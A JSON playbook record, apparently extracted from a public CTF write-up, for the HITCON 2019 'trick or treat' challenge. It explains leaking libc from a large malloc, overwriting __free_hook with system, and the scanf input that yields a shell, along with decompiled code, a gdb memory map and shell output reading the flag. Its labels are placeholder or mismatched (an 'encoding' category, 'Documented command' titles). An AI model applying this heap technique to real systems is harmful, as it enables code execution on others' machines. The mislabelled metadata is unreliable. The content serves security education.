@@ -1,0 +1,187 @@
+{
+  "id": "pwning-public-writeup-521a261e9f9f",
+  "technique_id": "TECH-1FDED60B605596AB",
+  "name": "trick or treat",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Hitcon 2019",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "The binary is very simple. It can malloc arbitrary size of chunk and leak heap address. Besides, user can overwrite memory twice: Glibc may use mmap to allocate heap memory if the request chunk size is sufficient large enough. For example, if user request to allocate 16M heap memory, the proc map may look like this: Libc base address is leaked because heap memory is just below the libc base: libc_base = heap_addr + request_size + 0x1000 - 0x10. Also, scanf(\"%lx %lx\") filters out non-hex character from input. After realizing none of one gadgets are useful for malloc_hook or free_hook, overwriting system to free_hook seems to be a promising idea as scanf only frees scratch buffer at the end. As a result, input 'c'*0x400 + ' ed' triggers system('ed') and lead to flag (thanks to b2xiao and jarsp):",
+  "concept": "The binary is very simple. It can malloc arbitrary size of chunk and leak heap address. Besides, user can overwrite memory twice: Glibc may use mmap to allocate heap memory if the request chunk size is sufficient large enough. For example, if user request to allocate 16M heap memory, the proc map may look like this: Libc base address is leaked because heap memory is just below the libc base: libc_base = heap_addr + request_size + 0x1000 - 0x10. Also, scanf(\"%lx %lx\") filters out non-hex character from input. After realizing none of one gadgets are useful for malloc_hook or free_hook, overwriting system to free_hook seems to be a promising idea as scanf only frees scratch buffer at the end. As a result, input 'c'*0x400 + ' ed' triggers system('ed') and lead to flag (thanks to b2xiao and jarsp):",
+  "objective": "Reproduce the documented solution for trick or treat and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2",
+    "Documented command 3"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "pwning/public-writeup",
+    "url": "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/trick_or_treat/readme.md",
+    "author": "pwning",
+    "license": "not stated",
+    "path": "hitcon2019/trick_or_treat/readme.md",
+    "commit": "f335f8e27289ab8cc74a0bb76006b4c852e37af5",
+    "retrieved_at": "2026-11-26T13:50:12.611383+00:00",
+    "content_sha256": "c265db27ef9f2756ff1e0693aab4d12154d9dfb53cfe76b01a8dd7d36c7c785b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "9538be3e6d74ec946a19f8ef901c8b7b211ebaff31de0c62d2960e94e8322eae",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/trick_or_treat/readme.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/pwning/public-writeup/blob/f335f8e27289ab8cc74a0bb76006b4c852e37af5/hitcon2019/trick_or_treat/readme.md"
+  ],
+  "source_repository": "pwning/public-writeup",
+  "author": "pwning",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:50:12.611397+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "trick or treat",
+      "encoding",
+      "Hitcon 2019"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "int main() {\n    // ...\n    __isoc99_scanf(\"%lu\", &size);\n    v7 = malloc(size);\n    if ( v7 ) {\n        printf(\"Magic:%p\\n\", v7);\n        for ( i = 0; i <= 1; ++i ) {\n            write(1, \"Offset & Value:\", 0x10uLL);\n            __isoc99_scanf(\"%lx %lx\", &v5, &v6);\n            v7[v5] = v6; // QWORD!\n        }\n    }\n    _exit(0);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb-peda$ vmmap\nStart              End                Perm      Name\n0x0000558dc78ea000 0x0000558dc78ec000 r-xp      /ctf/asterisk_alloc\n0x0000558dc7aeb000 0x0000558dc7aec000 r--p      /ctf/asterisk_alloc\n0x0000558dc7aec000 0x0000558dc7aed000 rw-p      /ctf/asterisk_alloc\n0x0000558dc8dbd000 0x0000558dc8dde000 rw-p      [heap]\n0x00007f07f3621000 0x00007f07f3808000 r-xp      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3808000 0x00007f07f3a08000 ---p      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3a08000 0x00007f07f3a0c000 r--p      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3a0c000 0x00007f07f3a0e000 rw-p      /lib/x86_64-linux-gnu/libc-2.27.so\n...",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "[+] Opening connection to {target_ip} on port 56746: Done\n[*] heap_addr = 0x7fb3a11da010\n[*] libc_addr = 0x7fb3a21db000\n[*] free_hook = 0x7fb3a25c88e8\n[*] Switching to interactive mode\n$ !/bin/sh\n$ whoami\ntrick_or_treat\n$ cat /home/trick_or_treat/flag\n<REDACTED_FLAG>\n[*] Got EOF while reading in interactive",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "int main() {\n    // ...\n    __isoc99_scanf(\"%lu\", &size);\n    v7 = malloc(size);\n    if ( v7 ) {\n        printf(\"Magic:%p\\n\", v7);\n        for ( i = 0; i <= 1; ++i ) {\n            write(1, \"Offset & Value:\", 0x10uLL);\n            __isoc99_scanf(\"%lx %lx\", &v5, &v6);\n            v7[v5] = v6; // QWORD!\n        }\n    }\n    _exit(0);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb-peda$ vmmap\nStart              End                Perm      Name\n0x0000558dc78ea000 0x0000558dc78ec000 r-xp      /ctf/asterisk_alloc\n0x0000558dc7aeb000 0x0000558dc7aec000 r--p      /ctf/asterisk_alloc\n0x0000558dc7aec000 0x0000558dc7aed000 rw-p      /ctf/asterisk_alloc\n0x0000558dc8dbd000 0x0000558dc8dde000 rw-p      [heap]\n0x00007f07f3621000 0x00007f07f3808000 r-xp      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3808000 0x00007f07f3a08000 ---p      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3a08000 0x00007f07f3a0c000 r--p      /lib/x86_64-linux-gnu/libc-2.27.so\n0x00007f07f3a0c000 0x00007f07f3a0e000 rw-p      /lib/x86_64-linux-gnu/libc-2.27.so\n...",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "[+] Opening connection to {target_ip} on port 56746: Done\n[*] heap_addr = 0x7fb3a11da010\n[*] libc_addr = 0x7fb3a21db000\n[*] free_hook = 0x7fb3a25c88e8\n[*] Switching to interactive mode\n$ !/bin/sh\n$ whoami\ntrick_or_treat\n$ cat /home/trick_or_treat/flag\n<REDACTED_FLAG>\n[*] Got EOF while reading in interactive",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:50:12.964104+00:00",
+  "updated_at": "2026-11-26T14:19:41.478264+00:00"
+}
